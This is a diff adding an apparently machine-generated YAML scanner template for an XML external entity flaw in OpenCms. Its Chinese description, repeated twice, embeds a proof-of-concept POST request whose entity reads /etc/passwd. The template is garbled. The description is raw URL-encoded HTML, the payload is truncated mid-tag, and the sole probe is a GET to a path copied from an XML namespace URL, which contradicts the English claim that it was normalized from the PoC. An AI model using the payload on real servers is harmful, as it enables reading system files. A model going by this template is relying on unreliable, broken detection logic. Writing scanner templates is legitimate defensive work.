@@ -1,0 +1,74 @@
+Id:
+VulnIde: 'vuln-Tss-4448'
+Name: 'OpenCMS XXE漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ns/cmis/core/200908/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      root:!:0:0
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-611'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】OpenCMS XXE漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cp%3E# OpenCMS XXE漏洞%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2023-12-20%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：CVE-2023-42344%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：OpenCMS 9.0.0 - 10.5.0 OpenCms 是一个专业级别的开源网站内容管理系统。由于服务端接收和解析了来自用户端的 XML 数据，且未对引用的外部实体进行适当处理，导致容易受到XML外部实体注入（XXE）攻击。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /opencms/cmisatom/cmis-online/query HTTP/1.1
+  Content-Type: application/cmisquery+xml
+  Connection: close
+  <?xml version='1.0' encoding='UTF-8'?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]><cmis:query xmlns:cmis="<http://docs.oasis-open.org/ns/cmis/core/200908/>"><cmis:statement>&test;</cmis:statement><cmis:searchAllVersions>false</cmis:searchAllVersions><cmis:includeAllowableActions>false</cmis:includeAllowableActions><cmis:includeRelationships>none</cmis:includeRelationships><cmis:renditionFilter>cmis:none</cmis:renditionFilt
+  
+  【判定依据】实体解析回显文件内容即判定。
+  【语料来源】xsssql（xsssql/aid-3667）
+Solution: |-
+  禁用外部实体解析（libxml SAFE_MODE 等），升级 XML 处理库版本。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=103667
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: OpenCMS XXE漏洞
+    Description: |
+      【语料描述】OpenCMS XXE漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cp%3E# OpenCMS XXE漏洞%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2023-12-20%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：CVE-2023-42344%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：OpenCMS 9.0.0 - 10.5.0 OpenCms 是一个专业级别的开源网站内容管理系统。由于服务端接收和解析了来自用户端的 XML 数据，且未对引用的外部实体进行适当处理，导致容易受到XML外部实体注入（XXE）攻击。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /opencms/cmisatom/cmis-online/query HTTP/1.1
+      Content-Type: application/cmisquery+xml
+      Connection: close
+      <?xml version='1.0' encoding='UTF-8'?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]><cmis:query xmlns:cmis="<http://docs.oasis-open.org/ns/cmis/core/200908/>"><cmis:statement>&test;</cmis:statement><cmis:searchAllVersions>false</cmis:searchAllVersions><cmis:includeAllowableActions>false</cmis:includeAllowableActions><cmis:includeRelationships>none</cmis:includeRelationships><cmis:renditionFilter>cmis:none</cmis:renditionFilt
+      
+      【判定依据】实体解析回显文件内容即判定。
+      【语料来源】xsssql（xsssql/aid-3667）
+    Solution: |
+      禁用外部实体解析（libxml SAFE_MODE 等），升级 XML 处理库版本。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: XML External Entity Injection (xsssql aid-3667)
+    Description: |
+      [Corpus] XML External Entity Injection in the component described by the article (aid-3667). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable external entity resolution and upgrade XML processing libraries.
+    AffectedProducts: ""
